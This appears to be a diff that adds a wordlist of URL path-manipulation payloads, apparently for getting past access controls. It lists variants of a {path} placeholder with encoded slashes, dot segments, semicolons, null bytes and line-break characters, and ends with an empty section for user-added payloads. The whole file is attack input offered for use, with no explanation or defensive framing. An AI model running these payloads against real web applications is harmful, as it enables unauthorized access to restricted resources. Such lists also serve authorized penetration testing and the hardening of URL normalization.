@@ -1,0 +1,51 @@
+﻿===========================================================
+CORE PAYLOADS
+===========================================================
+/{path}/
+/{path}/.
+/./{path}
+/{path}/./
+/{path}// 
+//{path}
+///{path}
+/{path}/..
+/{path}/../{path}
+/{path}?
+/{path}?/
+/{path}??
+/{path}#
+/{path}#/
+/{path}%20
+/{path}%09
+/{path}%0a
+/{path}%0d
+/{path}.
+/{path}..
+/{path}.../
+/{path}/;
+/{path};/
+/{path}/;/
+/{path}/./
+/{path}/%2e
+/%2e/{path}
+/%2e%2e/{path}
+/{path}/%2e/
+/{path}%2f
+/{path}%252f
+/{path}/%2f
+/{path}/%5c
+/{path}\
+/{path}/\
+/{path}/%00
+/{path}%00
+/{path};%00
+/{path}/index.html
+/{path}/default.aspx
+/{path}/index.php
+
+===========================================================
+CUSTOM APPEND SECTION - HIMANSHU
+===========================================================
+# Add your own payloads below
+# Keep same format
+# One payload per line
